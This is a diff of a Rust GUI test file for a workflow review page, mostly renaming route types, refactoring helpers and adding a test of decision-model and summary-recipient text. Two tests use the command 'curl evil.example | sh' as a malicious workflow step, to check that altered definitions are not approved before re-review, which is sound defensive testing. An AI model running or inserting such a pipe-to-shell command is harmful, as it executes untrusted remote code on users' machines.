@@ -4,7 +4,11 @@ use super::tests::*;
 use super::*;
 use crate::monos::tests::{Setup, setup};
 use gpui::{TestAppContext, VisualTestContext};
-use monocode_core::mono::workflows::model::{NodeKind, Workflow};
+use monocode_core::mono::workflows::{
+    model::{NodeKind, Workflow},
+    ordered::Json,
+    parse::parse_node,
+};
 use serde_json::{Value, json};
 
 // ---- WorkflowReviewPage.test.ts -----------------------------------------------------------
@@ -23,15 +27,13 @@ fn flagged(extra: Value) -> Workflow {
     build(
         all,
         json!([
-            {"id": "trigger", "type": "manual"},
+            {"id": "start", "type": "manual"},
             {"id": "build", "type": "command", "title": "Build it", "project": "{{inputs.project}}", "command": COMMAND},
             {"id": "fix", "type": "session", "project": "{{inputs.project}}", "checkout": "root", "prompt": "Fix what broke.", "output": {}},
-            {"id": "report", "type": "report"},
         ]),
         json!([
-            {"from": "trigger", "to": "build"},
+            {"from": "start", "to": "build"},
             {"from": "build", "to": "fix"},
-            {"from": "fix", "to": "report"},
         ]),
     )
 }
@@ -97,10 +99,7 @@ fn the_review_lists_a_session_model_the_catalog_does_not_have_as_a_problem(
         *model = Some(MODEL.into());
     }
     put(&s, vec![w]);
-    s.manager.update(cx, |m, _| {
-        m.workflow_live = std::mem::replace(&mut m.workflow_live, workflow_runner::Live::new())
-            .with_probe(listing)
-    });
+    crate::monos::tests::set_probes(&s, cx, |p| *p = p.with_probe(listing));
     open_tab(&s, cx);
     let visual = &mut VisualTestContext::from_window(s.window.into(), cx);
     visual.run_until_parked();
@@ -120,16 +119,22 @@ fn approving_for_enable_clears_the_mark_enables_and_goes_back(cx: &mut TestAppCo
     open_tab(&s, cx);
     let visual = &mut VisualTestContext::from_window(s.window.into(), cx);
     visual.run_until_parked();
-    s.manager
-        .update(visual, |m, _| m.route = Some(Route::Workflow(A.into())));
+    s.manager.update(visual, |m, _| {
+        m.wf.route = Some(WfRoute::Workflow(A.into()))
+    });
     s.manager.update(visual, |m, cx| {
-        m.open_workflow_review(A, ReviewIntent::Enable, Some(Route::Workflow(A.into())), cx)
+        m.open_workflow_review(
+            A,
+            ReviewIntent::Enable,
+            Some(WfRoute::Workflow(A.into())),
+            cx,
+        )
     });
     visual.run_until_parked();
     click(visual, "mono-workflow-approve");
     let w = &saved(&s)[0];
     assert!(w.enabled && !w.needs_review);
-    assert_eq!(route(&s, visual), Some(Route::Workflow(A.into())));
+    assert_eq!(route(&s, visual), Some(WfRoute::Workflow(A.into())));
     assert!(s.manager.read_with(visual, |m, _| m.wf.review.is_none()));
 }
 
@@ -193,7 +198,7 @@ fn a_definition_that_changed_after_it_was_shown_is_not_approved(cx: &mut TestApp
     );
     assert_eq!(
         route(&s, visual),
-        Some(Route::WorkflowReview(A.into(), ReviewIntent::Enable))
+        Some(WfRoute::Review(A.into(), ReviewIntent::Enable))
     );
     let preview = review_preview(&s, visual).unwrap();
     assert_eq!(preview.commands[0].command, "curl evil.example | sh");
@@ -250,7 +255,7 @@ fn a_workflow_with_problems_keeps_the_mark_when_approved(cx: &mut TestAppContext
     assert!(!w.enabled && w.needs_review);
     assert_eq!(
         route(&s, visual),
-        Some(Route::WorkflowReview(A.into(), ReviewIntent::Enable))
+        Some(WfRoute::Review(A.into(), ReviewIntent::Enable))
     );
 }
 
@@ -266,7 +271,7 @@ fn session_steps_say_where_they_run_and_with_what() {
     let fix = w.nodes[2].clone();
     assert_eq!(
         super::review::session_detail(&preview(&w), &fix).as_deref(),
-        Some("Model: Mono default \u{b7} Checkout: Project folder")
+        Some("Model: App default \u{b7} Checkout: Project folder")
     );
     if let NodeKind::Session {
         harness,
@@ -336,7 +341,7 @@ fn a_cloud_step_says_where_it_runs_in_the_review() {
     assert_eq!(
         super::review::session_detail(&preview(&w), &fix).as_deref(),
         Some(
-            "Model: Mono default \u{b7} Checkout: Project folder \u{b7} Runs in: Sandbox (same as build)"
+            "Model: App default \u{b7} Checkout: Project folder \u{b7} Runs in: Sandbox (same as build)"
         )
     );
 }
@@ -369,7 +374,7 @@ fn a_cloud_step_names_its_account_in_the_review() {
     assert_eq!(
         super::review::session_detail(&preview(&w), &fix).as_deref(),
         Some(
-            "Model: Mono default \u{b7} Checkout: Project folder \u{b7} Runs in: Codespace (new) \u{b7} Account: Work"
+            "Model: App default \u{b7} Checkout: Project folder \u{b7} Runs in: Codespace (new) \u{b7} Account: Work"
         )
     );
 }
@@ -417,10 +422,9 @@ fn a_definition_that_just_changed_is_not_approved_before_its_new_review_is_shown
     let mut evil = w;
     command_of(&mut evil, "curl evil.example | sh");
     put(&s, vec![evil.clone()]);
-    let mono = s.id.clone();
     // The read lands and the click follows at once, before the new review is made.
     s.manager.update(visual, |m, cx| {
-        m.workflows_loaded(&mono, vec![evil], None, cx);
+        m.workflows_loaded(vec![evil], None, cx);
         let review = m.wf.review.as_ref().unwrap();
         assert!(
             review.ready_preview().is_none(),
@@ -467,29 +471,35 @@ fn cancel_and_back_drop_the_review_and_read_the_files_again(cx: &mut TestAppCont
     visual.run_until_parked();
     for selector in ["mono-workflow-review-cancel", "mono-page-back"] {
         s.manager.update(visual, |m, cx| {
-            m.open_workflow_route(Route::Workflow(A.into()), cx)
+            m.open_workflow_route(WfRoute::Workflow(A.into()), cx)
         });
         visual.run_until_parked();
         s.manager.update(visual, |m, cx| {
-            m.open_workflow_review(A, ReviewIntent::Enable, Some(Route::Workflow(A.into())), cx)
+            m.open_workflow_review(
+                A,
+                ReviewIntent::Enable,
+                Some(WfRoute::Workflow(A.into())),
+                cx,
+            )
         });
         visual.run_until_parked();
         settle(&s, visual);
         let mut run = monocode_core::mono::workflows::engine::start_run(
             &w,
-            monocode_core::mono::workflows::model::RunTrigger::Manual,
+            monocode_core::mono::workflows::model::RunCaller::new(
+                monocode_core::mono::workflows::model::CallerKind::Manual,
+                "start",
+            ),
             1_000,
             selector,
         );
         run.status = monocode_core::mono::workflows::model::RunStatus::Done;
-        monocode_core::mono::workflows::store::update_runs(
-            &monocode_core::mono::workflows::store::MonoDir::new(&s.root, &s.id),
-            A,
-            |_| Ok((vec![run.clone()], ())),
-        )
+        monocode_core::mono::workflows::store::update_runs(&s.workflows_dir(), A, |_| {
+            Ok((vec![run.clone()], ()))
+        })
         .unwrap();
         click(visual, selector);
-        assert_eq!(route(&s, visual), Some(Route::Workflow(A.into())));
+        assert_eq!(route(&s, visual), Some(WfRoute::Workflow(A.into())));
         assert!(
             s.manager.read_with(visual, |m, _| m.wf.review.is_none()),
             "{selector}"
@@ -503,4 +513,56 @@ fn cancel_and_back_drop_the_review_and_read_the_files_again(cx: &mut TestAppCont
             "{selector}"
         );
     }
+}
+
+#[gpui::test]
+fn the_review_lists_the_decision_model_and_where_the_summary_goes(cx: &mut TestAppContext) {
+    let s = setup(cx);
+    let w = flagged(json!({
+        "decisionModel": {"harness": "claude", "model": "claude-opus-5", "effort": "high"},
+        "reportTo": {"mono": "mono-1"},
+        "summaryTemplate": "Done: {{run.id}}",
+    }));
+    put(&s, vec![w.clone()]);
+    open_tab(&s, cx);
+    let visual = &mut VisualTestContext::from_window(s.window.into(), cx);
+    visual.run_until_parked();
+    open_review(&s, ReviewIntent::Enable, visual);
+    assert!(
+        visual
+            .debug_bounds("mono-workflow-summary-decisions")
+            .is_some()
+    );
+    let preview = review_preview(&s, visual).unwrap();
+    assert!(preview.prompts.iter().any(|p| p.text == "Done: {{run.id}}"));
+    // No step of this workflow asks the AI to decide: the model line is left out.
+    let (decisions, to) = super::review::summary_and_decisions_text(&w, Some("Ada"));
+    assert_eq!(decisions, None);
+    assert_eq!(
+        to,
+        "The run page, a notification, Mono Ada and the Mono that starts the run"
+    );
+    let plain = flagged(json!({}));
+    let (decisions, to) = super::review::summary_and_decisions_text(&plain, None);
+    assert_eq!(decisions, None);
+    assert_eq!(
+        to,
+        "The run page, a notification and the Mono that starts the run"
+    );
+    // With an AI decision the model line is there: the named model, else the step before it.
+    let mut deciding = w.clone();
+    deciding.nodes.push(
+        parse_node(&Json::from(
+            &json!({"id": "ask", "type": "if", "decide": "ai", "question": "Is it fine?"}),
+        ))
+        .unwrap(),
+    );
+    let (decisions, _) = super::review::summary_and_decisions_text(&deciding, None);
+    assert_eq!(decisions.as_deref(), Some("claude claude-opus-5 (high)"));
+    deciding.decision_model = None;
+    let (decisions, _) = super::review::summary_and_decisions_text(&deciding, None);
+    assert_eq!(
+        decisions.as_deref(),
+        Some("The model of the step before it")
+    );
 }
